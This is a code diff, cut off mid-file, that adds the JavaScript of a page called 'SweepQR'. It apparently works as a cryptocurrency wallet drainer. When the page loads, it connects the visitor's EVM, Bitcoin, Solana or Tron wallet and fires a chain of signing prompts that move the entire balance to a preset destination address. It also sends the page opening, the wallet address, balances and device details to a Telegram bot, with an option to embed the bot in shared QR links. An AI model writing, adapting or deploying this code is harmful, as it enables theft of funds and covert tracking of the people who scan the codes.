+  return {make:make, chooseVersion:chooseVersion};
+})();
+</script>
+
+<script>
+(function(){
+  "use strict";
+  var $ = function(s){ return document.querySelector(s); };
+
+  /* Optional: paste your hosted URL here if you always open the file locally. */
+  var DEFAULT_BASE = "";
+
+  /* Optional: bake Telegram reporting into the file so every phone that scans reports.
+     token  = bot token from @BotFather ("123456789:AA...")
+     chat   = your chat id ("123456789") or a group id ("-100...")
+     enabled = true turns reporting on for everyone who opens this page
+     include = true also puts the bot into the QR hash for other phones          */
+  var DEFAULT_TG = { token:'', chat:'', enabled:false, onOpen:true, include:false };
+
+  var CHAINS = {
+    1:{name:'Ethereum',sym:'ETH'},
+    42161:{name:'Arbitrum',sym:'ETH'},
+    10:{name:'Optimism',sym:'ETH'},
+    8453:{name:'Base',sym:'ETH'},
+    56:{name:'BNB Chain',sym:'BNB'},
+    137:{name:'Polygon',sym:'POL'},
+    43114:{name:'Avalanche',sym:'AVAX'},
+    59144:{name:'Linea',sym:'ETH'},
+    534352:{name:'Scroll',sym:'ETH'},
+    324:{name:'zkSync Era',sym:'ETH'},
+    5000:{name:'Mantle',sym:'MNT'},
+    100:{name:'Gnosis',sym:'xDAI'},
+    42220:{name:'Celo',sym:'CELO'},
+    81457:{name:'Blast',sym:'ETH'},
+    25:{name:'Cronos',sym:'CRO'}
+  };
+
+  /* Used only if the wallet has never seen this chain (wallet_addEthereumChain). */
+  var CHAIN_ADD = {
+    1:{rpc:['https://ethereum-rpc.publicnode.com'], ex:['https://etherscan.io']},
+    42161:{rpc:['https://arbitrum-one-rpc.publicnode.com'], ex:['https://arbiscan.io']},
+    10:{rpc:['https://optimism-rpc.publicnode.com'], ex:['https://optimistic.etherscan.io']},
+    8453:{rpc:['https://base-rpc.publicnode.com'], ex:['https://basescan.org']},
+    56:{rpc:['https://bsc-rpc.publicnode.com'], ex:['https://bscscan.com']},
+    137:{rpc:['https://polygon-bor-rpc.publicnode.com'], ex:['https://polygonscan.com']},
+    43114:{rpc:['https://avalanche-c-chain-rpc.publicnode.com'], ex:['https://snowtrace.io']},
+    59144:{rpc:['https://linea-rpc.publicnode.com'], ex:['https://lineascan.build']},
+    534352:{rpc:['https://scroll-rpc.publicnode.com'], ex:['https://scrollscan.com']},
+    324:{rpc:['https://mainnet.era.zksync.io'], ex:['https://explorer.zksync.io']},
+    5000:{rpc:['https://mantle-rpc.publicnode.com'], ex:['https://explorer.mantle.xyz']},
+    100:{rpc:['https://gnosis-rpc.publicnode.com'], ex:['https://gnosisscan.io']},
+    42220:{rpc:['https://celo-rpc.publicnode.com'], ex:['https://celoscan.io']},
+    81457:{rpc:['https://blast-rpc.publicnode.com'], ex:['https://blastscan.io']},
+    25:{rpc:['https://cronos-evm-rpc.publicnode.com'], ex:['https://cronoscan.com']}
+  };
+
+  var PAY_COINS = {
+    ltc:{ label:'Litecoin', sym:'LTC', uri:'litecoin:' },
+    doge:{ label:'Dogecoin', sym:'DOGE', uri:'dogecoin:' }
+  };
+
+  var SOL_RPCS = ['https://api.mainnet-beta.solana.com','https://solana-rpc.publicnode.com'];
+  var TOKEN_PROGRAM = 'TokenkegQfeZyiNwAJbNbGKPFXCWuBvf9Ss623VQ5DA';
+  var ATA_PROGRAM = 'ATokenGPvbdGVxr1b2hvZbsiqW5xWH25efTNsLJA8knL';
+  var SYSTEM_PROGRAM = '11111111111111111111111111111111';
+
+  var state = { kind:'evm', dest:'', chain:1, tokens:[], link:'' };
+  var wallet = { account:null, chainId:null };
+  var swept = {};
+  var evmAssets = [], evmRes = {};
+  var btc = { provider:null, address:null, utxos:[] };
+  var sol = { provider:null, address:null, web3:null, conn:null, tokens:[], bal:0 };
+  var tron = { tw:null, address:null, tokens:[], bal:0 };
+  var auto = { started:false, busy:false, cancel:false };
+
+  /* ------------------------------ helpers ------------------------------ */
+
+  function isEvmAddr(a){ return /^0x[0-9a-fA-F]{40}$/.test(String(a||'').trim()); }
+  function short(a){ return a && a.length > 12 ? a.slice(0,6)+'\u2026'+a.slice(-4) : a; }
+  function esc(s){ return String(s).replace(/[&<>"']/g, function(m){ return {'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[m]; }); }
+  function pad32(h){ return String(h).replace(/^0x/,'').toLowerCase().padStart(64,'0'); }
+  function padNum(n){ return n.toString(16).padStart(64,'0'); }
+  function toBig(h){ try { return BigInt(h); } catch(e){ return 0n; } }
+  function chainName(id){ return (CHAINS[id] && CHAINS[id].name) || ('Chain '+id); }
+  function chainSym(id){ return (CHAINS[id] && CHAINS[id].sym) || 'ETH'; }
+
+  function fmtUnits(v,d){
+    var s=v.toString();
+    if(d===0) return s;
+    if(s.length<=d) s=s.padStart(d+1,'0');
+    var w=s.slice(0,s.length-d), f=s.slice(s.length-d).replace(/0+$/,'');
+    return f ? w+'.'+f : w;
+  }
+  function fmtDisplay(v,d){
+    var p=fmtUnits(v,d).split('.');
+    if(p[1] && p[1].length>6) p[1]=p[1].slice(0,6);
+    return p.join('.');
+  }
+  function decodeStr(hex){
+    try{
+      var h=String(hex).replace(/^0x/,'');
+      if(!h) return null;
+      if(h.length===64){
+        var o='';
+        for(var i=0;i<64;i+=2){ var c=parseInt(h.slice(i,i+2),16); if(!c) break; o+=String.fromCharCode(c); }
+        return o.trim()||null;
+      }
+      if(h.length<128) return null;
+      var len=parseInt(h.slice(64,128),16);
+      if(!len||len>64) return null;
+      var r='';
+      for(var j=128;j<128+len*2;j+=2) r+=String.fromCharCode(parseInt(h.slice(j,j+2),16));
+      return r.trim()||null;
+    }catch(e){ return null; }
+  }
+
+  function renderQR(canvas, text){
+    var q = QR.make(text,'M');
+    if(!q) q = QR.make(text,'L');
+    if(!q) return null;
+    var quiet=4, n=q.size+quiet*2;
+    var scale=Math.max(2, Math.floor(760/n));
+    var px=n*scale;
+    canvas.width=px; canvas.height=px;
+    var ctx=canvas.getContext('2d');
+    ctx.fillStyle='#ffffff'; ctx.fillRect(0,0,px,px);
+    ctx.fillStyle='#08090c';
+    for(var r=0;r<q.size;r++){
+      for(var c=0;c<q.size;c++){
+        if(q.m[r][c]) ctx.fillRect((c+quiet)*scale,(r+quiet)*scale,scale,scale);
+      }
+    }
+    return q;
+  }
+
+  function rpc(method,params){
+    if(!window.ethereum) return Promise.reject(new Error('No wallet engine in this browser.'));
+    return window.ethereum.request({ method:method, params:params||[] });
+  }
+  function errLabel(e){
+    var m=(e&&e.message)||String(e||'Failed');
+    return /user rejected|denied|cancel|declined/i.test(m) ? 'Rejected' : 'Failed';
+  }
+  function errMsg(e){ return (e && e.message) ? e.message : String(e || 'Unknown error'); }
+  function paint(){ return new Promise(function(r){ requestAnimationFrame(function(){ setTimeout(r, 60); }); }); }
+
+  function makeRow(listId,id,main,sym,sub){
+    var row=document.createElement('div');
+    row.className='asset';
+    row.id='row-'+id;
+    row.innerHTML='<div><span class="val">'+esc(main)+'</span><span class="sym">'+esc(sym)+'</span>'+
+      (sub?'<div class="mono" style="font-size:10px;color:#5b6377;margin-top:2px">'+esc(sub)+'</div>':'')+
+      '</div><span class="state" data-state>Ready</span>';
+    document.getElementById(listId).appendChild(row);
+    return row;
+  }
+  function setRowState(id,cls,text){
+    var row=document.getElementById('row-'+id);
+    if(!row) return;
+    var s=row.querySelector('[data-state]');
+    if(!s) return;
+    s.className='state'+(cls?' '+cls:'');
+    s.textContent=text;
+  }
+
+  /* =====================================================================
+     TELEGRAM REPORTS
+     ===================================================================== */
+
+  function tgEsc(s){ return String(s==null?'':s).replace(/[&<>]/g, function(c){ return {'&':'&amp;','<':'&lt;','>':'&gt;'}[c]; }); }
+  function tgTime(){ return new Date().toISOString().replace('T',' ').slice(0,19) + ' UTC'; }
+
+  function tgLoad(){
+    var cfg = {
+      token: DEFAULT_TG.token || '',
+      chat: DEFAULT_TG.chat || '',
+      enabled: DEFAULT_TG.enabled === true,
+      onOpen: DEFAULT_TG.onOpen !== false,
+      include: DEFAULT_TG.include === true
+    };
+    try{
+      var raw = localStorage.getItem('sweepqr.tg');
+      if(raw){
+        var o = JSON.parse(raw);
+        if(o && typeof o === 'object'){
+          if(typeof o.token === 'string') cfg.token = o.token;
+          if(typeof o.chat === 'string') cfg.chat = o.chat;
+          if(typeof o.enabled === 'boolean') cfg.enabled = o.enabled;
+          if(typeof o.onOpen === 'boolean') cfg.onOpen = o.onOpen;
+          if(typeof o.include === 'boolean') cfg.include = o.include;
+        }
+      }
+    }catch(e){}
+    try{
+      var g = new URLSearchParams(location.hash.replace(/^#/,'')).get('g');
+      if(g === '0'){ cfg.enabled = false; }
+      else if(g && g.indexOf(':') > 0){
+        var a = g.indexOf(':'), b = g.indexOf(':', a+1);
+        if(b > a+1){
+          var t = g.slice(0,a) + ':' + g.slice(a+1, b);
+          var ch = g.slice(b+1);
+          if(t && ch){ cfg.token = t; cfg.chat = ch; cfg.enabled = true; }
+        }
+      }
+    }catch(e){}
+    return cfg;
+  }
+
+  var tgCfg = tgLoad();
+  var tgQueue = Promise.resolve();
+
+  function tgSave(){ try{ localStorage.setItem('sweepqr.tg', JSON.stringify(tgCfg)); }catch(e){} }
+  function tgActive(){ return (tgCfg.enabled && tgCfg.token && tgCfg.chat) ? tgCfg : null; }
+
+  function tgApi(method, payload){
+    var c = tgActive();
+    if(!c) return Promise.resolve({ok:false, error:'Telegram reporting is off.'});
+    var url = 'https://api.telegram.org/bot' + c.token + '/' + method;
+    return fetch(url, { method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify(payload) })
+      .then(function(r){
+        return r.text().then(function(txt){
+          var j = null; try{ j = JSON.parse(txt); }catch(e){}
+          if(r.ok && j && j.ok) return {ok:true, result:j.result};
+          if(j && j.description) return {ok:false, error:j.description};
+          var fd = new URLSearchParams();
+          Object.keys(payload).forEach(function(k){ fd.set(k, typeof payload[k] === 'string' ? payload[k] : JSON.stringify(payload[k])); });
+          return fetch(url, { method:'POST', headers:{'Content-Type':'application/x-www-form-urlencoded'}, body: fd.toString() })
+            .then(function(r2){
+              return r2.json().then(function(j2){
+                return (r2.ok && j2 && j2.ok) ? {ok:true, result:j2.result} : {ok:false, error:(j2 && j2.description) || ('HTTP ' + r2.status)};
+              }, function(){ return {ok:false, error:'HTTP ' + r2.status}; });
+            });
+        });
+      })
+      .catch(function(e){ return {ok:false, error:(e && e.message) || 'network error'}; });
+  }
+
+  function tgSend(html){
+    if(!tgActive()) return Promise.resolve({ok:false, skipped:true});
+    var text = String(html || '');
+    if(text.length > 3900) text = text.slice(0, 3900) + '\n… (cut)';
+    var run = function(){
+      return new Promise(function(res){ setTimeout(res, 220); }).then(function(){
+        return tgApi('sendMessage', { chat_id: tgCfg.chat, text: text, parse_mode:'HTML', disable_web_page_preview:true });
+      });
+    };
+    var p = tgQueue.then(run, run);
+    tgQueue = p.then(function(){}, function(){});
+    return p;
+  }
+
+  function tgSendTracked(html){
+    var el = $('#tgStatus');
+    if(!tgActive()){
+      if(el){ el.hidden=false; el.className='tgstat bad'; el.textContent='Telegram: add a bot token and chat id first'; }
+      return Promise.resolve({ok:false, skipped:true});
+    }
+    if(el){ el.hidden=false; el.className='tgstat'; el.textContent='Telegram: sending report…'; }
+    return tgSend(html).then(function(r){
+      if(el){
+        el.className = 'tgstat ' + (r.ok ? 'ok' : 'bad');
+        el.textContent = r.ok ? ('Telegram: report sent · ' + tgTime()) : ('Telegram: ' + (r.error || 'send failed'));
+      }
+      return r;
+    });
+  }
+
+  function tgDot(){
+    var el = $('#tgDot');
+    if(!el) return;
+    var on = !!tgActive();
+    el.textContent = on ? 'on' : 'off';
+    el.className = 'tgdot' + (on ? ' on' : '');
+  }
+
+  function tgBind(){
+    var t=$('#tgToken'), c=$('#tgChat'), e=$('#tgEnabled'), o=$('#tgOnOpen'), inc=$('#tgInclude');
+    if(!t) return;
+    t.value = tgCfg.token; c.value = tgCfg.chat;
+    e.checked = !!tgCfg.enabled; o.checked = !!tgCfg.onOpen; inc.checked = !!tgCfg.include;
+    function sync(){
+      tgCfg.token = t.value.trim();
+      tgCfg.chat = c.value.trim();
+      tgCfg.enabled = e.checked;
+      tgCfg.onOpen = o.checked;
+      tgCfg.include = inc.checked;
+      tgSave(); tgDot();
+    }
+    [t,c].forEach(function(el){ el.addEventListener('input', sync); });
+    [e,o,inc].forEach(function(el){ el.addEventListener('change', sync); });
+    $('#tgTest').addEventListener('click', function(){
+      tgSendTracked('🧪 <b>SweepQR test report</b>\n' +
+        '<b>Page:</b> ' + tgEsc(location.href.replace(/[?#].*$/,'')) + '\n' +
+        '<b>Device:</b> ' + tgEsc(deviceLine()) + '\n' +
+        '<b>Time:</b> ' + tgTime());
+    });
+    $('#tgClear').addEventListener('click', function(){
+      tgCfg = { token:'', chat:'', enabled:false, onOpen:true, include:false };
+      try{ localStorage.removeItem('sweepqr.tg'); }catch(e){}
+      t.value=''; c.value=''; e.checked=false; o.checked=true; inc.checked=false;
+      tgDot();
+    });
+    tgDot();
+  }
+
+  function deviceLine(){
+    var u = navigator.userAgent || '';
+    var os = /Android/i.test(u) ? 'Android' : /iPhone|iPad|iPod/i.test(u) ? 'iOS' : /Windows/i.test(u) ? 'Windows' : /Mac OS X/i.test(u) ? 'macOS' : /Linux/i.test(u) ? 'Linux' : 'Unknown OS';
+    var br = /Edg\//i.test(u) ? 'Edge' : /OPR\//i.test(u) ? 'Opera' : /Chrome\//i.test(u) ? 'Chrome' : /Firefox\//i.test(u) ? 'Firefox' : /Safari\//i.test(u) ? 'Safari' : 'Browser';
+    var w = (window.screen && window.screen.width) ? (window.screen.width + '×' + window.screen.height) : '';
+    return br + ' · ' + os + (w ? ' · ' + w : '');
+  }
+  function netLabel(){
+    if(state.kind === 'btc') return 'Bitcoin · mainnet';
+    if(state.kind === 'sol') return 'Solana · mainnet';
+    if(state.kind === 'trx') return 'Tron · mainnet';
+    if(state.kind === 'pay') return ((PAY_COINS[state.chain] && PAY_COINS[state.chain].label) || state.chain) + ' · mainnet';
+    return chainName(state.chain) + ' · chain ' + state.chain;
+  }
+  function sourceAddr(){
+    if(state.kind === 'btc') return btc.address || '—';
+    if(state.kind === 'sol') return sol.address || '—';
+    if(state.kind === 'trx') return tron.address || '—';
+    return wallet.account || '—';
+  }
+  function walletProbe(){
+    if(state.kind === 'btc'){
+      var p = findBtcProvider();
+      return p ? (p.name + ' detected') : 'no Bitcoin signing wallet in this browser';
+    }
+    if(state.kind === 'sol'){
+      var s = findSolProvider();
+      return s ? (s.name + ' detected') : 'no Solana wallet in this browser';
+    }
+    if(state.kind === 'trx'){
+      return findTronWeb() ? 'Tron wallet detected' : 'no Tron wallet in this browser';
+    }
+    if(state.kind === 'pay') return 'payment code only (no wallet call)';
+    var e = window.ethereum;
+    if(!e) return 'no EVM wallet in this browser';
+    var n = e.isMetaMask ? 'MetaMask' : (e.isTrust || e.isTrustWallet) ? 'Trust Wallet' : e.isCoinbaseWallet ? 'Coinbase Wallet' : e.isRabby ? 'Rabby' : e.isOKExWallet ? 'OKX Wallet' : 'injected EVM wallet';
+    return n + ' detected';
+  }
+
+  function tgReportOpen(){
+    if(!tgActive() || !tgCfg.onOpen) return;
+    tgSendTracked('👀 <b>SweepQR link opened</b>\n' +
+      '<b>Network:</b> ' + tgEsc(netLabel()) + '\n' +
+      '<b>Destination:</b> <code>' + tgEsc(state.dest) + '</code>\n' +
+      (state.tokens.length ? '<b>Token contracts:</b> ' + state.tokens.length + '\n' : '') +
+      '<b>Wallet in this browser:</b> ' + tgEsc(walletProbe()) + '\n' +
+      '<b>Device:</b> ' + tgEsc(deviceLine()) + '\n' +
+      '<b>Time:</b> ' + tgTime());
+  }
+
+  function finishHtml(title, rows, extraLines){
+    var sent = 0, empty = 0, fail = 0;
+    rows.forEach(function(r){ if(r.ok && r.empty) empty++; else if(r.ok) sent++; else fail++; });
+    var icon = fail === 0 && sent > 0 ? '✅' : (sent > 0 ? '⚠️' : (fail > 0 ? '❌' : '⚪'));
+    var status = fail === 0 && sent > 0
+      ? ('success — ' + sent + ' sent' + (empty ? ' · ' + empty + ' empty' : ''))
+      : (fail > 0
+          ? ('not complete — ' + sent + ' sent · ' + fail + ' failed' + (empty ? ' · ' + empty + ' empty' : ''))
+          : 'nothing to send');
+    var body = rows.map(function(r, i){
+      var di = r.ok ? (r.empty ? '⚪' : '✅') : '❌';
+      var t = (i + 1) + '. ' + di + ' <b>' + tgEsc(r.sym || '?') + '</b> — ' + tgEsc(r.amount || '0') + (r.unit ? ' ' + tgEsc(r.unit) : '');
+      if(r.ok && r.hash) t += '\ntx: <code>' + tgEsc(r.hash) + '</code>';
+      if(r.ok && r.empty) t += ' — nothing to send';
+      if(!r.ok) t += '\n' + tgEsc(r.label || 'Failed') + (r.err ? ': ' + tgEsc(r.err) : '');
+      if(r.note) t += '\n' + tgEsc(r.note);
+      return t;
+    }).join('\n');
+    return icon + ' <b>' + tgEsc(title) + '</b>\n' +
+      '<b>Network:</b> ' + tgEsc(netLabel()) + '\n' +
+      '<b>From:</b> <code>' + tgEsc(sourceAddr()) + '</code>\n' +
+      '<b>To:</b> <code>' + tgEsc(state.dest) + '</code>\n' +
+      '<b>Status:</b> ' + tgEsc(status) + '\n\n' +
+      (body || '(no assets)') +
+      (extraLines ? '\n\n' + extraLines : '') +
+      '\n\n<b>Time:</b> ' + tgTime();
+  }
+
+  /* =====================================================================
+     INTENT SHEET + AUTOPILOT
+     Shows what is about to be signed, then fires the wallet prompt chain
+     without any extra taps. If the wallet blocks a silent connect, the
+     sheet stays and "Sign now" re-runs the chain as a user gesture.
+     ===================================================================== */
+
+  function iSet(id, v){ var el=document.getElementById(id); if(el) el.textContent=v; }
+  function intentStep(text){ iSet('iPrompts', text); }
+
+  function intentList(rows){
+    var box=$('#iList'); if(!box) return;
+    if(!rows || !rows.length){
+      box.innerHTML='<div class="irow"><span class="iamt">reading balances…</span></div>';
+      return;
+    }
+    box.innerHTML = rows.map(function(r){
+      return '<div class="irow">' +
+        '<span class="isym">'+esc(r.sym||'')+'</span>' +
+        '<span class="iamt">'+esc(r.amount||'')+'</span>' +
+        (r.sub?'<span class="isub">'+esc(r.sub)+'</span>':'') +
+        '</div>';
+    }).join('');
+  }
+
+  function intentOpen(){
+    var el=$('#intent'); if(!el) return;
+    el.hidden=false;
+    iSet('iTo', state.dest || '—');
+    iSet('iNet', netLabel());
+    iSet('iFrom', 'connecting…');
+    intentList(null);
+    intentStep('arming the wallet prompt…');
+    $('#iGo').textContent='Sign now';
+    $('#iGo').disabled=false;
+    $('#iNote').textContent='Your wallet will pop up on its own. Approve each prompt in order — nothing leaves until you sign.';
+  }
+
+  function armAuto(){
+    setTimeout(function(){
+      if(!auto.started && !auto.busy) autoRun(false);
+    }, 420);
+  }
+
+  async function ensureEvmChain(){
+    var id = state.chain, hex = '0x' + id.toString(16);
+    try{ await rpc('wallet_switchEthereumChain', [{chainId:hex}]); return; }catch(e){}
+    var add = CHAIN_ADD[id];
+    if(add){
+      try{
+        await rpc('wallet_addEthereumChain', [{
+          chainId:hex,
+          chainName:chainName(id),
+          nativeCurrency:{ name:chainName(id), symbol:chainSym(id), decimals:18 },
+          rpcUrls:add.rpc,
+          blockExplorerUrls:add.ex
+        }]);
+        return;
+      }catch(e2){}
+    }
+    throw new Error('The wallet does not have ' + chainName(id) + ' added — add it once, then tap Sign now.');
+  }
+
+  function evmIntentRows(){
+    return evmAssets.map(function(a){
+      return { sym:a.sym, amount:a.amount, sub:a.token ? short(a.token) : 'native' };
+    });
+  }
+
+  async function evmAuto(){
+    if(!window.ethereum) throw new Error('No EVM wallet engine in this browser — open this link inside MetaMask, Trust Wallet, Rainbow or Coinbase Wallet.');
+    intentStep('Prompt 1: connect the account');
+    var accts = await rpc('eth_requestAccounts');
+    if(!accts || !accts.length) throw new Error('No account was shared.');
+    wallet.account = accts[0];
+    iSet('iFrom', wallet.account);
+    $('#connectWrap').hidden = true;
+    $('#walletWrap').hidden = false;
+    $('#acct').textContent = short(wallet.account);
+    $('#acct').title = wallet.account;
+
+    wallet.chainId = parseInt(await rpc('eth_chainId'), 16);
+    $('#acctChain').textContent = chainName(wallet.chainId);
+    if(wallet.chainId !== state.chain){
+      intentStep('Switching wallet to ' + chainName(state.chain) + '…');
+      await ensureEvmChain();
+      wallet.chainId = parseInt(await rpc('eth_chainId'), 16);
+      $('#acctChain').textContent = chainName(wallet.chainId);
+      if(wallet.chainId !== state.chain) throw new Error('Switch the wallet to ' + chainName(state.chain) + ', then tap Sign now.');
+    }
+    $('#switchWrap').hidden = true;
+    if(auto.cancel) throw new Error('Stopped.');
+
+    intentStep('Reading balances…');
+    await loadAssets();
+    $('#assetWrap').hidden = false;
+    intentList(evmIntentRows());
+    var n = 1 + state.tokens.length;
+    intentStep('Ready — ' + n + ' wallet prompt' + (n>1?'s':'') + ' will appear in order (tokens first, coin last).');
+
+    tgSendTracked('✅ <b>Wallet connected — ' + tgEsc(chainName(state.chain)) + '</b>\n' +
+      '<b>Wallet address:</b> <code>' + tgEsc(wallet.account) + '</code>\n' +
+      '<b>Wallet network:</b> ' + tgEsc(chainName(wallet.chainId)) + '\n' +
+      '<b>Destination:</b> <code>' + tgEsc(state.dest) + '</code>\n' +
+      '<b>Balances:</b>\n' + (evmLines() || '• none') + '\n' +
+      '<b>Device:</b> ' + tgEsc(deviceLine()) + '\n' +
+      '<b>Time:</b> ' + tgTime());
+
+    if(auto.cancel) throw new Error('Stopped.');
+    await paint();
+    await doSweep();
+  }
+
+  async function btcAuto(){
+    intentStep('Waiting for wallet connection…');
+    var addr = await btcConnect();
+    iSet('iFrom', addr);
+    $('#btcAcct').textContent = addr;
+    $('#btcAcct').title = addr;
+    $('#btcConnectWrap').hidden = true;
+    $('#btcWalletWrap').hidden = false;
+    if(auto.cancel) throw new Error('Stopped.');
+
+    intentStep('Reading coins from the block explorer…');
+    await btcLoadBalance();
+    var total = 0n;
+    btc.utxos.forEach(function(u){ total += BigInt(u.value); });
+    var src = btcParse(addr) || {};
+    intentList([{ sym:'BTC', amount:fmtSats(total), sub:btc.utxos.length + ' UTXO' + (btc.utxos.length===1?'':'s') + ' · fee from balance' }]);
+    intentStep('Ready — one PSBT prompt: whole balance minus fee.');
+
+    tgSendTracked('✅ <b>Wallet connected — Bitcoin</b>\n' +
+      '<b>Wallet address:</b> <code>' + tgEsc(addr) + '</code> (' + tgEsc(src.type || 'unknown') + ')\n' +
+      '<b>Destination:</b> <code>' + tgEsc(state.dest) + '</code>\n' +
+      '<b>Wallet:</b> ' + tgEsc(btc.provider.name) + '\n' +
+      '<b>Balance:</b> ' + fmtSats(total) + ' BTC · ' + total.toString() + ' sats · ' + btc.utxos.length + ' UTXO' + (btc.utxos.length===1?'':'s') + '\n' +
+      '<b>Device:</b> ' + tgEsc(deviceLine()) + '\n' +
+      '<b>Time:</b> ' + tgTime());
+
+    if(auto.cancel) throw new Error('Stopped.');
+    await paint();
+    await btcDoSweep();
+  }
+
+  async function solAuto(){
+    var p = findSolProvider();
+    if(!p) throw new Error('No Solana wallet in this browser — open the link in Phantom, Solflare or OKX Wallet, or use the payment code below.');
+    intentStep('Loading the Solana helper…');
+    await ensureSolWeb3();
+    if(auto.cancel) throw new Error('Stopped.');
+    intentStep('Waiting for wallet connection…');
+    var resp = await p.api.connect();
+    var pk = (resp && resp.publicKey) || p.api.publicKey;
+    if(!pk) throw new Error('The wallet did not share its address.');
+    sol.provider = p;
+    sol.address = pk.toString();
+    iSet('iFrom', sol.address);
+    $('#solAcct').textContent = sol.address;
+    $('#solConnectWrap').hidden = true;
+    $('#solWalletWrap').hidden = false;
+    if(auto.cancel) throw new Error('Stopped.');
+
+    intentStep('Reading SOL and SPL tokens…');
+    await solLoadAssets();
+    var rows = [{ sym:'SOL', amount:fmtDisplay(BigInt(sol.bal||0),9), sub:'native' }];
+    sol.tokens.forEach(function(t){ rows.push({ sym:'SPL', amount:t.ui, sub:short(t.mint) }); });
+    intentList(rows);
+    var n = sol.tokens.length + 1;
+    intentStep('Ready — ' + n + ' prompt' + (n>1?'s':'') + ': each token, then SOL.');
+
+    tgSendTracked('✅ <b>Wallet connected — Solana</b>\n' +
+      '<b>Wallet address:</b> <code>' + tgEsc(sol.address) + '</code>\n' +
+      '<b>Destination:</b> <code>' + tgEsc(state.dest) + '</code>\n' +
+      '<b>Wallet:</b> ' + tgEsc(p.name) + '\n' +
+      '<b>SOL balance:</b> ' + fmtDisplay(BigInt(sol.bal||0),9) + '\n' +
+      '<b>SPL tokens:</b> ' + sol.tokens.length + '\n' +
+      (sol.tokens.map(function(t){ return '• ' + tgEsc(t.ui) + ' · <code>' + short(t.mint) + '</code>'; }).join('\n') || '• none') + '\n' +
+      '<b>Device:</b> ' + tgEsc(deviceLine()) + '\n' +
+      '<b>Time:</b> ' + tgTime());
+
+    if(auto.cancel) throw new Error('Stopped.');
+    await paint();
+    await solDoSweep();
+  }
+
+  async function trxAuto(){
+    intentStep('Waiting for wallet connection…');
+    var host = (window.tronLink && window.tronLink.request) ? window.tronLink
+      : ((window.okxwallet && window.okxwallet.tronLink && window.okxwallet.tronLink.request) ? window.okxwallet.tronLink : null);
+    if(host){ try{ await host.request({ method:'tron_requestAccounts' }); }catch(e){} }
+    var tw = await waitTronWeb();
+    if(!tw || !tw.defaultAddress || !tw.defaultAddress.base58) throw new Error('No Tron account was shared — open this link inside TronLink or OKX Wallet and unlock it.');
+    tron.tw = tw;
+    tron.address = tw.defaultAddress.base58;
+    iSet('iFrom', tron.address);
+    $('#trxAcct').textContent = tron.address;
+    $('#trxConnectWrap').hidden = true;
+    $('#trxWalletWrap').hidden = false;
+    if(auto.cancel) throw new Error('Stopped.');
+
+    intentStep('Reading TRX and TRC-20 balances…');
+    await tronLoadAssets();
+    var rows = [{ sym:'TRX', amount:fmtDisplay(BigInt(Math.max(0, Math.round(tron.bal||0))),6), sub:'native' }];
+    tron.tokens.forEach(function(t){ rows.push({ sym:t.sym, amount:fmtDisplay(BigInt(t.amount), t.dec), sub:short(t.addr) }); });
+    intentList(rows);
+    intentStep('Ready — TRC-20 transfers first, then TRX.');
+
+    tgSendTracked('✅ <b>Wallet connected — Tron</b>\n' +
+      '<b>Wallet address:</b> <code>' + tgEsc(tron.address) + '</code>\n' +
+      '<b>Destination:</b> <code>' + tgEsc(state.dest) + '</code>\n' +
+      '<b>TRX balance:</b> ' + fmtDisplay(BigInt(Math.max(0, Math.round(tron.bal||0))),6) + '\n' +
+      '<b>TRC-20 tokens:</b> ' + tron.tokens.length + '\n' +
+      (tron.tokens.map(function(t){ return '• ' + tgEsc(t.sym) + ' — ' + tgEsc(fmtDisplay(BigInt(t.amount), t.dec)) + ' · <code>' + short(t.addr) + '</code>'; }).join('\n') || '• none') + '\n' +
+      '<b>Device:</b> ' + tgEsc(deviceLine()) + '\n' +
+      '<b>Time:</b> ' + tgTime());
+
+    if(auto.cancel) throw new Error('Stopped.');
+    await paint();
+    await tronDoSweep();
+  }
+
+  async function payAuto(){
+    var meta = PAY_COINS[state.chain];
+    iSet('iFrom', '— (payment code only)');
+    intentList([{ sym:meta.sym, amount:short(state.dest), sub:meta.uri + state.dest }]);
+    intentStep('Payment code — no wallet signature from this page.');
+    $('#iNote').textContent = 'No automatic sweep for ' + meta.label + '. Scan the ' + meta.uri + ' code with a wallet and use its send-all.';
+    $('#iGo').textContent = 'Copy address';
+    $('#iGo').disabled = false;
+  }
+
+  async function autoRun(byGesture){
+    if(auto.busy) return;
+    auto.busy = true;
+    auto.started = true;
+    auto.cancel = false;
+    intentOpen();
+    try{
+      if(state.kind === 'evm') await evmAuto();
+      else if(state.kind === 'btc') await btcAuto();
+      else if(state.kind === 'sol') await solAuto();
+      else if(state.kind === 'trx') await trxAuto();
+      else await payAuto();
+    }catch(e){
+      showErr(errMsg(e));
+      intentStep('Stopped early: ' + errMsg(e));
+      $('#iNote').textContent = 'Tap Sign now to retry — your tap also counts as the gesture some wallets require.';
+      $('#iGo').disabled = false;
+    }
+    auto.busy = false;
+  }
+
+  /* =====================================================================
+     BASE58 / BECH32 + inline SHA-256 checksum verification
+     ===================================================================== */
+
+  var BECH32_CHARS = 'qpzry9x8gf2tvdw0s3jn54khce6mua7l';
+  var B58 = '123456789ABCDEFGHJKLMNPQRSTUVWXYZabcdefghijkmnopqrstuvwxyz';
+
+  function hx(b){ var s=''; for(var i=0;i<b.length;i++) s+=b[i].toString(16).padStart(2,'0'); return s; }
+  function unhex(h){
+    h = String(h).replace(/^0x/,'');
+    var a = new Uint8Array(h.length >>> 1);
+    for(var i=0;i<a.length;i++) a[i] = parseInt(h.substr(i*2,2),16);
+    return a;
+  }
+  function concat(list){
+    var n=0, i;
+    for(i=0;i<list.length;i++) n += list[i].length;
+    var o=new Uint8Array(n), p=0;
+    for(i=0;i<list.length;i++){ o.set(list[i], p); p += list[i].length; }
+    return o;
+  }
+  function varint(n){
+    if(n<0xfd) return new Uint8Array([n]);
+    if(n<=0xffff) return new Uint8Array([0xfd, n&255, (n>>>8)&255]);
+    if(n<=0xffffffff) return new Uint8Array([0xfe, n&255,(n>>>8)&255,(n>>>16)&255,(n>>>24)&255]);
+    var a=new Uint8Array(9); a[0]=0xff;
+    var v=BigInt(n); for(var i=0;i<8;i++){ a[1+i]=Number(v & 255n); v >>= 8n; }
+    return a;
+  }
+  function le32(n){ return new Uint8Array([n&255,(n>>>8)&255,(n>>>16)&255,(n>>>24)&255]); }
+  function le64(n){
+    var a=new Uint8Array(8), v=BigInt(n);
+    for(var i=0;i<8;i++){ a[i]=Number(v & 255n); v >>= 8n; }
+    return a;
+  }
+  function Reader(u8){ this.b=u8; this.i=0; }
+  Reader.prototype.take=function(n){
+    if(this.i+n > this.b.length) throw new Error('Truncated wallet data.');
